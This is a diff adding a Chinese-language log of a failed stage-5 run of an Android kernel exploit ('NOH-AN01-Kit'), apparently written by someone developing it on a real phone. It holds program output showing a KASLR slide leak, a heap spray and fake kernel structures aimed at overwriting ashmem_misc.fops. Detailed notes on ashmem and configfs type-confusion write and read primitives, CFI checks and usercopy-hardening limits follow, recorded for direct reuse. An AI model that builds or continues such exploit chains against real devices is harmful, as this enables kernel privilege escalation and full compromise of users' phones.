@@ -1,0 +1,50 @@
+阶段 5 首次尝试记录（2026-12-27 02:46，boot B，slide=0xad3e00000）
+==============================================================
+程序：NOH-AN01-Kit/probe/stage5（stage34.c 派生，未成功跑完，原因如下）
+
+输出摘录（/data/local/tmp/stage5_stdout.txt）：
+[     0.002] ==== stage5 start ==== uid=2000 pid=8054
+[     0.406] [*] slide round 0: text=63 raw=63
+[     0.431] [*] slide: matched=63 valid=63 cand=ad3e00000 score=63 kok=62 kbad=0
+[     0.431] [+] KASLR slide=ad3e00000 image_text=ffffff8adbe80000 ashmem_misc.fops=ffffff8adece5978
+[     0.431] [*] prepare_kernel_page: mm_objs_per_slab=34
+...
+[    13.093] [+] leaked mm_struct=ffffffd477824ec0 base=ffffffd477820000 obj=21
+[    13.095] [*] payload_base=ffffffd47781f180 fake_lock=ffffffd4778204d0 fake_w0=ffffffd4778213a0 fake_task=ffffffd477822380 fake_fops=ffffffd477820180 target=ffffff8adece5978
+[    13.246] [*] order3 absorb: pairs=1366 skbs=4098 pages=8196
+[    13.250] [*] reclaim sends=24/24 (payload page ffffffd477820000)
+[    13.336] [-] stamp fd 3 (<4) needed; abort
+[    13.338] [-] prepare_stamp_fds failed
+EXIT=3  （在触发 sched_setattr 之前就干净失败，没有写内核任何东西）
+
+原因：新写目标 ashmem_misc.fops=...5978 的低字节 0x78 → pselect 位图需要 fd 3 有效，
+旧 stage34 的 prepare_stamp_fds 对 fd<4 直接 abort。
+修复（已编进新 stage5，尚未在设备上验证）：把 g_logfd/reclaim socket 挪到 >=400 后，
+对 0..319 中位图需要的 fd 统一 dup2(/dev/null)（含 0..3）。
+
+随后设备从 adb 消失（重启后 USB 只剩 MTP+虚拟CD，ADB 接口未出现）→ 阻塞：需用户解锁手机并确认 USB 调试开启。
+
+【本轮静态确认的 4.14 阶段5 细节（供下次直接使用）】
+- configfs_read_file(.cfi 0x4b0bf4)：取 filp->private_data(0x118) 作 configfs_buffer；
+  锁 +0x20 mutex；若 [buf+0x60] needs_read_fill != 0 走 fill（会崩）；
+  ==0 时调用 simple_read_from_buffer(buf, count, ppos, [buf+0x10]=page, [buf+0x00]=count)。
+  因 ashmem_open 把 asma->name[0..10] 写死 "dev/ashmem/" → count 巨大有效。
+- configfs_write_bin_file(.cfi 0x4b17a4)：查 [buf+0x64]==0（否则 EBUSY），置 [buf+0x65]=1；
+  *ppos+count <= (int32)[buf+0x70](bin_buffer_size) 时直接 simple_write_to_buffer(
+     to=[buf+0x68](bin_buffer), avail=bin_buffer_size, ppos, from=user, count)；
+  否则看 [buf+0x74](cb_max_size)（0 则跳去 __vmalloc 分支）。→ 设 bin_buffer_size=0x02020202,
+  cb_max_size=0，用 pwrite(fd,data,len,pos) 即写 base+pos。
+- CFI 区间核对：__vfs_read 区间 base 0x1ddd2a0 cnt 0xdc（configfs_read_file 0x1ddd384 ✓）；
+  __vfs_write 区间 base 0x1dde3fc cnt 0xd0（configfs_write_bin_file 0x1dde4e8 ✓）；
+  vfs_ioctl 区间 base 0x1dd1f30 cnt 0xe3（ashmem_ioctl 0x1dd20f4 ✓）。
+- ashmem_open(.cfi 0x10ae83c)：kmem_cache_alloc(带 __GFP_ZERO) → private_data=asma，
+  asma[0..10]="dev/ashmem/"（qword "dev/ashm"+ word "me/"? 实际按字节 dev/ashmem/），
+  asma+0x110/0x118 自链 list，+0x130 prot_mask=7；不碰 file->f_op。
+- ashmem_ioctl SET_NAME(0x41007701)：strncpy_from_user(sp+0x10, user, 0x100) →
+  asma->name 若未 mmap（[asma+0x120]==0）则逐字节把 sp+0x10 拷到 asma+0xb，遇 0 字节即停（含该 0）。
+  → blob 可经“全非零一遍 + 从高到低逐位补 0（每次 SET_NAME 以该位 0 结尾）”写入。
+- ashmem_area->name 起始 0，configfs_buffer 字段全部落在 name 内（0x00..0x110），
+  故 blob 下标 = asma 偏移 - 11。
+- HARDENED_USERCOPY 反汇编确认（__check_object_size 0x3b7308 → __check_heap_object 0x38e738）：
+  slab 对象仅在 cache 有 usercopy 区（kmalloc 类）时放行，专用 cache（task_struct/cred/mm）会 abort；
+  内核 text [0x1000..0x1e10000) 禁止 copy_to_user（.rodata/.data 放行）。
